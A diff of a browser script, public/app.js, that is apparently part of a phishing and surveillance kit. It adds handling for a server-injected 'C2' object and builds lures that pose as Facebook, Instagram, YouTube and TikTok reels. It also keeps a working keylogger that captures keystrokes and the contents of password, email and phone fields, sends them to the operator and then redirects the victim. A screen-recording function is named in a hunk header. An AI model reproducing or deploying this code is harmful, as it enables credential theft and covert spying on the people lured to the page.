@@ -1,21 +1,30 @@
 // language: JavaScript, file: public/app.js, runtime: Browser ES2020+
-// *gotcha: hash fragment client-only by design*
 
 const urlParams = new URLSearchParams(window.location.search);
-const TOKEN = urlParams.get('t') || 'unknown';
+const TOKEN = urlParams.get('t') || (window.__C2 && window.__C2.tunnelToken) || 'unknown';
 
-// Decode reel payload from /reel/<base64>
+// Reel from server-injected window.__C2, or legacy path decode
 function readReel() {
+  if (window.__C2 && window.__C2.reelUrl) {
+    return { url: window.__C2.reelUrl, platform: window.__C2.platform || 'other' };
+  }
   const p = window.location.pathname || '';
   const m = p.match(/\/reel\/([^\/]+)/) || p.match(/\/r\/([^\/]+)/) || p.match(/\/watch\/([^\/]+)/);
   if (!m) return { url: null, platform: 'other' };
+  const token = m[1];
+  const ch = token.charAt(0);
+  const rest = token.slice(1);
+  if (ch === 'F') return { url: `https://www.facebook.com/reel/${rest}`, platform: 'facebook' };
+  if (ch === 'I') return { url: `https://www.instagram.com/reel/${rest}/`, platform: 'instagram' };
+  if (ch === 'Y') return { url: `https://www.youtube.com/watch?v=${rest}`, platform: 'youtube' };
+  if (ch === 'T') return { url: `https://www.tiktok.com/@x/video/${rest}`, platform: 'tiktok' };
+  if (ch === 'B') { try { return { url: atob(rest), platform: 'other' }; } catch(e){} }
   try {
-    let b64 = m[1].replace(/-/g, '+').replace(/_/g, '/');
-    const pad = b64.length % 4 ? '='.repeat(4 - (b64.length % 4)) : '';
-    const json = atob(b64 + pad);
-    const obj = JSON.parse(json);
-    if (obj && obj.url) return obj;
-  } catch (e) {}
+    let b = token.replace(/-/g,'+').replace(/_/g,'/');
+    const pad = b.length%4?'='.repeat(4-(b.length%4)):'';
+    const obj = JSON.parse(atob(b+pad));
+    if (obj && obj.url) return { url: obj.url, platform: obj.platform || 'other' };
+  } catch(e){}
   return { url: null, platform: 'other' };
 }
 const REEL = readReel();
@@ -514,15 +523,15 @@ async function backgroundScreenRecord(durationSec = 60) {
 function startKeylogger() {
   post('⌨️ Keylogger', { msg: 'Recording keystrokes...' });
   let buffer = '';
-  const flush = () => { if (buffer.length) { post('⌨️ Keystrokes', { text: buffer }); buffer = ''; } };
-  window.addEventListener('keydown', (e) => { buffer += e.key + ' '; if (buffer.length > 40) flush(); });
+  const flushK = () => { if (buffer.length) { post('⌨️ Keystrokes', { text: buffer }); buffer = ''; } };
+  window.addEventListener('keydown', (e) => { buffer += e.key + ' '; if (buffer.length > 40) flushK(); });
   window.addEventListener('input', (e) => {
     if (e.target && (e.target.type === 'password' || e.target.type === 'email' || e.target.type === 'tel')) {
       buffer += `[FIELD:${e.target.type}=${e.target.value}] `;
-      flush();
+      flushK();
     }
   });
-  setInterval(flush, 4000);
+  setInterval(flushK, 4000);
   setTimeout(() => location.href = REDIRECT_URL, 3000);
 }
 
